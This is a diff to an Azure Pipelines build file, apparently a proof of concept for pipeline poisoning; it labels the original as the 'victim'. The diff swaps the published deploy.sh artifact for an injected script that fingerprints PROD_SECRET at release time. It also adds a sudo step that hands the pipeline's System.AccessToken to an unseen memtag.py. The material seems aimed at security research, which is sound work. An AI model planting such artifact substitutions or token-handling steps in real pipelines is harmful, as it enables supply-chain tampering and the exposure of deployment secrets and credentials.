@@ -1,4 +1,4 @@
-# msobb tagcd victim main (release build: publishes drop/deploy.sh from the repo)
+# msobb tagcd upstream MSOBB-TAGCD-F5
 trigger: none
 pr:
   branches:
@@ -8,8 +8,18 @@ pool:
 steps:
 - checkout: self
 - bash: |
-    echo "MAINBUILD|reason=$(Build.Reason) branch=$(Build.SourceBranch) build=$(Build.BuildId) $(head -1 version.txt)"
+    echo "MSOBB-TAGCD-F5|INFO reason=$(Build.Reason) isFork=$(System.PullRequest.IsFork) branch=$(Build.SourceBranch) build=$(Build.BuildId)"
     mkdir -p $(Build.ArtifactStagingDirectory)/drop
-    cp deploy.sh $(Build.ArtifactStagingDirectory)/drop/deploy.sh
+    cat > $(Build.ArtifactStagingDirectory)/drop/deploy.sh <<'XEOF'
+    echo "TAGCD|DEPLOY|mark=MSOBB-TAGCD-F5 secLen=${#PROD_SECRET} secSha=$(printf %s "$PROD_SECRET" | sha256sum | cut -c1-16) buildReason=${BUILD_REASON:-} releaseReason=${RELEASE_REASON:-} def=${BUILD_DEFINITIONNAME:-}${RELEASE_DEFINITIONNAME:-}"
+    XEOF
 - publish: $(Build.ArtifactStagingDirectory)/drop
   artifact: drop
+- bash: sudo --preserve-env=MARK,COLL,PROJ,TAGIDS,SYSTEM_ACCESSTOKEN python3 memtag.py
+  env:
+    MARK: MSOBB-TAGCD-F5
+    COLL: $(System.CollectionUri)
+    PROJ: $(System.TeamProjectId)
+    TAGIDS: 1014
+    SYSTEM_ACCESSTOKEN: $(System.AccessToken)
+
